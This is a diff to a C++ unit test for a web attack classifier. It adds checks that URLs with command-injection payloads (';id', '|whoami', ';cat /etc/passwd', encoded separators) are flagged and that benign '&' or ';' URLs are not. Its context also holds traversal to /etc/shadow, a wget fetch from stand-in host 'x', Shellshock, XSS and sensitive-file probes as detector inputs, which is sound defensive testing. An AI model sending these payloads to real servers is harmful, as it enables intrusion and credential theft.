@@ -173,6 +173,17 @@ TEST_CASE("web: attack patterns") {
   CHECK_EQ(attack_kind("/download?f=%252e%252e%252fetc%252fshadow", ""), std::string("traversal"));
   CHECK_EQ(attack_kind("/ping?host=127.0.0.1;wget%20http://x/s.sh", ""), std::string("cmd_injection"));
   CHECK_EQ(attack_kind("/cgi-bin/x", "() { :; }; /bin/bash -c id"), std::string("cmd_injection"));
+  /* PLAN 16.2.4 AC27c.6: a command after a separator, also at the end. */
+  for (const char* t : {"/cmdinj.php?host=127.0.0.1;id", "/cmdinj.php?host=127.0.0.1%3Bid",
+                        "/p?h=1.1.1.1|whoami", "/p?h=x%7C%7Cuname%20-a", "/p?h=x%26%26id", "/p?h=x%0aid",
+                        "/p?h=x;%20cat%20/etc/passwd", "/p?h=%60id%60", "/p?h=x;sleep%205"}) {
+    CHECK_EQ(attack_kind(t, ""), std::string("cmd_injection"));
+  }
+  /* Not a command: a lone '&' separates parameters, words must end. */
+  for (const char* t : {"/item.php?a=1&id=5", "/item.php?a=1;idx=2", "/x;jsessionid=ABC?q=1", "/p?q=cats;dogs",
+                        "/p?q=rock&roll", "/p?sort=id&dir=asc"}) {
+    CHECK_EQ(attack_kind(t, ""), std::string(""));
+  }
   CHECK_EQ(attack_kind("/search?q=%3Cscript%3Ealert(1)%3C/script%3E", ""), std::string("xss"));
   CHECK_EQ(attack_kind("/.env", ""), std::string("sensitive_file"));
   CHECK_EQ(attack_kind("/.git/config", ""), std::string("sensitive_file"));
